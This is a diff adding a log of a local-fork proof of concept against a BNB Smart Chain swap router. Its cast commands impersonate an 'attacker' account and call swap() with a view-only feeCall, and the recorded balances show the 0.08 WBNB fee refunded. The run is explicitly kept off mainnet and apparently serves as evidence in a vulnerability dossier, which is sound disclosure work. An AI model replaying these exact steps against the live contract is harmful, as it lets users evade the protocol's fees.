@@ -1,0 +1,25 @@
+# Fresh-pin fork proof — BSC block 142286200 (publicnode archive/recent state), anvil 1.10.1 local fork (port 28765, chain-id 56)
+# No mainnet transaction was broadcast; all actions below were local fork-state simulation.
+
+# Setup
+cast rpc anvil_setBalance 0x000000000000000000000000000000000000bEEF 0x56BC75E2D63100000 --rpc-url http://127.0.0.1:28765
+cast rpc anvil_impersonateAccount 0x000000000000000000000000000000000000bEEF --rpc-url http://127.0.0.1:28765
+cast send 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c 'deposit()' --value 10ether --from 0x...bEEF --unlocked --rpc-url local  # gasUsed 45038, status 1
+cast send 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c 'approve(address,uint256)' 0x5aFF6048F8ab4b8418456664d1c89df785C2A247 max --from 0x...bEEF --unlocked --rpc-url local # gasUsed 46364, status 1
+
+# Before swap (at fork block 142286200 state)
+attacker WBNB = 10000000000000000000 (10 WBNB)
+router WBNB   = 2817674076715 wei
+router.totalFeesBnb = 5935980305642689017 wei ($5.9359803056 BNB)
+router.swapCount = 2861
+
+# Call: swap(quote=(WBNB,USDT,10e18,9.92e18,0.08e18,0,2000000000), swapCall=(OKX DexRouter, TokenApprove, 0x8da5cb5b owner()), feeCall=(OKX, TokenApprove, 0x8da5cb5b owner()), proposedInviter=0)
+# feeCall.data is OKX DexRouter.owner() view selector (0x8da5cb5b); no tokens spent; feeAmountIn 0.08 WBNB returned/refunded.
+# Result: tx 0x4672dc35fa67874d707058bc78bcecaefa30591fe1d36d8d878072763631b28c status=1 (success), gasUsed=156587, effectiveGasPrice=50000000 wei
+# Logs show: WBNB transfer attacker->router 10e18; approves to TokenApprove 0.08e18 then 0 / 9.92e18 then 0; WBNB transfer router->attacker 10e18 (full refund); referral settle event zeros; router Swapped event amountOut=0, fee=0, volume=0.
+# After swap
+attacker WBNB = 10000000000000000000 (full 10 WBNB refunded; 0 fees retained)
+router WBNB   = 2817674076715 wei (unchanged)
+router.totalFeesBnb = 5935980305642689017 wei (unchanged)
+router.swapCount = 2862 (+1)
+# Note: this proves feeCall validation/refund/bypass path live at fresh pin; swapCall was a no-op view so tokenOut delta 0 (minAmountOut=0). Dossier fork proof (poc_local_fee_bypass.log) executed the real OKX swap at block 141871768 and showed identical output for honest vs bypass with 0.08 WBNB refunded.
